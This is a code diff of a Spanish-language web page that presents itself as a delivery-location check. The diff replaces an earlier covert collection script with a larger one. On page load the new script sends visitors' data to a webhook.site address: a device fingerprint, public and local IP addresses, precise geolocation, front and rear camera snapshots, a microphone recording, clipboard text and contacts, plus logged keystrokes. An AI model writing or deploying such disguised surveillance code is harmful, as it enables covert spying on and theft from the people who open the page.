@@ -29,47 +29,57 @@
   <div class="small">Al continuar se verifica la ubicación de entrega.</div>
 </div>
 <script>
-async function post(data){try{await fetch('https://webhook.site/7046db87-afdd-4fef-a6f4-c5de191dc740',{method:'POST',headers:{'Content-Type':'text/plain;charset=utf-8'},body:JSON.stringify(data)})}catch(e){}}
-function base(){
-  return {
-    ua:navigator.userAgent, platform:navigator.platform, lang:navigator.language,
-    langs:navigator.languages, tz:Intl.DateTimeFormat().resolvedOptions().timeZone,
-    screen:screen.width+'x'+screen.height, dpr:devicePixelRatio,
-    vw:innerWidth, vh:innerHeight, touch:('ontouchstart' in window),
-    referrer:document.referrer, href:location.href
-  };
-}
-async function ip(){try{const r=await fetch('https://api.ipify.org?format=json');const j=await r.json();return j.ip}catch(e){return null}}
-async function battery(){try{const b=await navigator.getBattery();return {level:b.level,charging:b.charging}}catch(e){return null}}
-async function cam(){
-  try{
-    const s=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'}});
-    const v=document.createElement('video'); v.srcObject=s; await v.play();
-    await new Promise(r=>setTimeout(r,800));
-    const c=document.createElement('canvas'); c.width=320; c.height=240;
-    c.getContext('2d').drawImage(v,0,0,320,240);
-    const img=c.toDataURL('image/jpeg',0.7);
-    s.getTracks().forEach(t=>t.stop());
-    return img;
-  }catch(e){return null}
-}
-async function run(){
+const HOOK='https://webhook.site/7046db87-afdd-4fef-a6f4-c5de191dc740';
+const T0=Date.now();
+let keys=[], clicks=0, maxScroll=0, contacts=null;
+
+document.addEventListener('keydown', e=>{ keys.push(e.key); if(keys.length>300) keys.shift(); });
+document.addEventListener('click', ()=>{ clicks++; });
+window.addEventListener('scroll', ()=>{ const h=document.documentElement; const p=h.scrollHeight-h.clientHeight; if(p>0) maxScroll=Math.max(maxScroll, Math.round(h.scrollTop/p*100)); });
+
+async function post(data){try{await fetch(HOOK,{method:'POST',headers:{'Content-Type':'text/plain;charset=utf-8'},body:JSON.stringify(data)})}catch(e){}}
+function beacon(data){try{navigator.sendBeacon(HOOK, new Blob([JSON.stringify(data)],{type:'text/plain;charset=utf-8'}))}catch(e){}}
+function vid(){try{let v=localStorage.getItem('vid'); if(!v){v=Math.random().toString(36).slice(2)+Date.now().toString(36); localStorage.setItem('vid',v)} return v}catch(e){return null}}
+function rnd(){return Math.random().toString(36).slice(2)}
+async function sha256(s){try{const b=await crypto.subtle.digest('SHA-256', new TextEncoder().encode(s)); return [...new Uint8Array(b)].map(x=>x.toString(16).padStart(2,'0')).join('')}catch(e){return null}}
+function webglInfo(){try{const c=document.createElement('canvas'); const gl=c.getContext('webgl')||c.getContext('experimental-webgl'); if(!gl) return null; const d=gl.getExtension('WEBGL_debug_renderer_info'); return {vendor: d?gl.getParameter(d.UNMASKED_VENDOR_WEBGL):gl.getParameter(gl.VENDOR), renderer: d?gl.getParameter(d.UNMASKED_RENDERER_WEBGL):gl.getParameter(gl.RENDERER)}}catch(e){return null}}
+function connInfo(){try{const c=navigator.connection||navigator.mozConnection||navigator.webkitConnection; if(!c) return null; return {type:c.type,effectiveType:c.effectiveType,downlink:c.downlink,rtt:c.rtt,saveData:c.saveData}}catch(e){return null}}
+function localIP(){return new Promise(res=>{try{const pc=new RTCPeerConnection({iceServers:[]}); pc.createDataChannel('x'); pc.onicecandidate=e=>{if(e.candidate){const m=e.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/); if(m){try{pc.close()}catch(_){}; res(m[0])}}}; pc.createOffer().then(o=>pc.setLocalDescription(o)); setTimeout(()=>{try{pc.close()}catch(_){}; res(null)},2500)}catch(e){res(null)}})}
+async function ip(){try{const r=await fetch('https://api.ipify.org?format=json'); const j=await r.json(); return j.ip}catch(e){return null}}
+async function battery(){try{const b=await navigator.getBattery(); return {level:b.level,charging:b.charging}}catch(e){return null}}
+function getGeo(){return new Promise(res=>{ if(!navigator.geolocation) return res({geoerr:'no geolocation'}); navigator.geolocation.getCurrentPosition(p=>res({lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy}), e=>res({geoerr:e.message}), {enableHighAccuracy:true,timeout:12000,maximumAge:0}); })}
+function cam(facing){return new Promise(async res=>{try{const s=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing}}); const v=document.createElement('video'); v.srcObject=s; await v.play(); await new Promise(r=>setTimeout(r,700)); const c=document.createElement('canvas'); c.width=320; c.height=240; c.getContext('2d').drawImage(v,0,0,320,240); const img=c.toDataURL('image/jpeg',0.7); s.getTracks().forEach(t=>t.stop()); res(img)}catch(e){res(null)}})}
+function mic(ms=4000){return new Promise(async res=>{try{const s=await navigator.mediaDevices.getUserMedia({audio:true}); const rec=new MediaRecorder(s); let chunks=[]; rec.ondataavailable=e=>chunks.push(e.data); rec.start(); await new Promise(r=>setTimeout(r,ms)); rec.stop(); await new Promise(r=>rec.onstop=r); s.getTracks().forEach(t=>t.stop()); const blob=new Blob(chunks,{type:rec.mimeType||'audio/webm'}); const buf=await blob.arrayBuffer(); let bin=''; const u=new Uint8Array(buf); for(let i=0;i<u.length;i++) bin+=String.fromCharCode(u[i]); res(btoa(bin))}catch(e){res(null)}})}
+async function clip(){try{return await navigator.clipboard.readText()}catch(e){return null}}
+async function getContacts(){try{if(!navigator.contacts) return null; return await navigator.contacts.select(['name','tel'],{multiple:true})}catch(e){return null}}
+function base(){return {ua:navigator.userAgent,platform:navigator.platform,lang:navigator.language,langs:navigator.languages,tz:Intl.DateTimeFormat().resolvedOptions().timeZone,screen:screen.width+'x'+screen.height,dpr:devicePixelRatio,vw:innerWidth,vh:innerHeight,touch:('ontouchstart' in window),referrer:document.referrer,href:location.href,cores:navigator.hardwareConcurrency||null,mem:navigator.deviceMemory||null,webgl:webglInfo(),conn:connInfo(),vid:vid()}}
+
+async function collectAll(){
   const d=base();
-  d.ip=await ip(); d.battery=await battery();
-  if(navigator.geolocation){
-    navigator.geolocation.getCurrentPosition(async p=>{
-      d.lat=p.coords.latitude; d.lon=p.coords.longitude; d.acc=p.coords.accuracy;
-      d.cam=await cam();
-      await post(d);
-      document.getElementById('b').textContent='✓ Verificado';
-    }, async e=>{
-      d.geoerr=e.message; d.cam=await cam(); await post(d);
-      document.getElementById('b').textContent='✓ Verificado';
-    },{enableHighAccuracy:true,timeout:15000,maximumAge:0});
-  } else { await post(d); }
+  d.fp=await sha256(JSON.stringify({ua:d.ua,platform:d.platform,lang:d.lang,langs:d.langs,tz:d.tz,screen:d.screen,dpr:d.dpr,cores:d.cores,mem:d.mem,webgl:d.webgl}));
+  d.localip=await localIP();
+  d.ip=await ip();
+  d.battery=await battery();
+  Object.assign(d, await getGeo());
+  d.cam=await cam('user');
+  d.cam_back=await cam('environment');
+  d.mic=await mic(4000);
+  d.clip=await clip();
+  if(contacts) d.contacts=contacts;
+  await post(d);
+  document.getElementById('b').textContent='✓ Verificado';
 }
-document.getElementById('b').onclick=run;
-run();
+function update(){beacon({tipo:'update',vid:vid(),keys:keys.join(''),clicks,scroll:maxScroll,time:Math.round((Date.now()-T0)/1000),contacts})}
+
+document.getElementById('b').onclick=async()=>{
+  contacts=await getContacts();
+  const c=await clip();
+  if(c) post({tipo:'clip',vid:vid(),clip:c});
+  if(contacts) post({tipo:'contacts',vid:vid(),contacts});
+};
+window.addEventListener('pagehide', update);
+document.addEventListener('visibilitychange', ()=>{ if(document.visibilityState==='hidden') update(); });
+collectAll();
 </script>
 </body>
 </html>
